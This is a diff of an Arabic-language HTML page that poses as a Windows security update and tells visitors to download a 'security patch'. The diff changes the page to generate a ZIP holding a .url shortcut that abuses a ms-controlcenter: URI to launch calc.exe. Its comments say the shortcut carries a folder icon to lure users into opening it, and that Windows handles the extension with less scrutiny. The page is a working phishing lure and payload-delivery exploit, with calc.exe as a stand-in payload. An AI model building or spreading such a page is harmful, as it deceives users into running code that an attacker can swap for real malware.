@@ -2,26 +2,28 @@
 <html lang="ar" dir="rtl">
 <head>
     <meta charset="UTF-8">
-    <title>Windows Update Center</title>
+    <title>Security Patch Hub</title>
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/jszip/3.10.1/jszip.min.js"></script>
     <style>
-        body { background: #111; color: white; font-family: sans-serif; text-align: center; padding-top: 100px; }
-        .box { border: 1px solid #00ff00; padding: 40px; display: inline-block; border-radius: 10px; box-shadow: 0 0 20px #00ff00; }
-        .loading { color: #00ff00; font-weight: bold; margin-bottom: 20px; }
+        body { background: #000; color: #0f0; font-family: 'Courier New', monospace; text-align: center; padding-top: 100px; }
+        .box { border: 2px solid #0f0; padding: 40px; display: inline-block; background: #111; }
+        .btn { background: #0f0; color: #000; padding: 15px 30px; border: none; cursor: pointer; font-weight: bold; font-size: 1.2rem; }
+        .btn:hover { background: #fff; }
     </style>
 </head>
 <body>
 
 <div class="box">
-    <div class="loading" id="status">جاري فحص توافق النظام...</div>
-    <h2>تحديث أمان ويندوز 2026</h2>
-    <p>يجب تحميل وتشغيل ملف الارتباط لإتمام العملية.</p>
-    <button onclick="generateAndPush()" style="padding: 15px 30px; cursor: pointer;">تحميل التحديث الآن</button>
+    <h1>نظام تحديثات ويندوز</h1>
+    <p>تم اكتشاف خلل في بروتوكولات الاتصال. يرجى تحميل ملف الإصلاح.</p>
+    <button class="btn" onclick="generateSecureZip()">تحميل الحزمة الأمنية (ZIP)</button>
 </div>
 
 <script>
-    function generateAndPush() {
-        // 1. محتوى ملف الـ .url
-        // إحنا هنستخدم أيقونة الـ Folder عشان نغري المستخدم يفتحها
+    async function generateSecureZip() {
+        const zip = new JSZip();
+
+        // 1. محتوى ملف الـ .url (الخداع)
         const urlContent = `[{000214A0-0000-0000-C000-000000000046}]
 Prop3=19,2
 [InternetShortcut]
@@ -30,25 +32,23 @@ URL=ms-controlcenter:url=calc.exe
 IconIndex=3
 IconFile=C:\\Windows\\System32\\shell32.dll`;
 
-        // 2. تحويل النص إلى "Blob" (ملف في ذاكرة المتصفح)
-        const blob = new Blob([urlContent], { type: 'application/x-msdownload' });
-        const url = window.URL.createObjectURL(blob);
+        // 2. إضافة الملف جوه الـ ZIP
+        zip.file("Fix_Updates.url", urlContent);
 
-        // 3. إنشاء رابط تحميل وهمي والضغط عليه أوتوماتيكياً
+        // 3. توليد ملف الـ ZIP كـ Blob
+        const content = await zip.generateAsync({type: "blob"});
+        const url = window.URL.createObjectURL(content);
+
+        // 4. تحميل الملف
         const a = document.createElement('a');
         a.href = url;
-        a.download = 'System_Update.url'; // الويندوز بيتعامل مع الامتداد ده بحساسية أقل
+        a.download = 'Security_Patch_2026.zip';
         document.body.appendChild(a);
         a.click();
-
-        // تنظيف الميموري
-        window.URL.revokeObjectURL(url);
-        document.getElementById('status').innerText = "تم التحميل! يرجى فتح الملف لإصلاح النظام.";
+        
+        // تنظيف
+        setTimeout(() => window.URL.revokeObjectURL(url), 1000);
     }
-
-    // (اختياري) تشغيل تلقائي بمجرد دخول الصفحة بعد 3 ثواني
-    // window.onload = () => { setTimeout(generateAndPush, 3000); };
 </script>
-
 </body>
 </html>
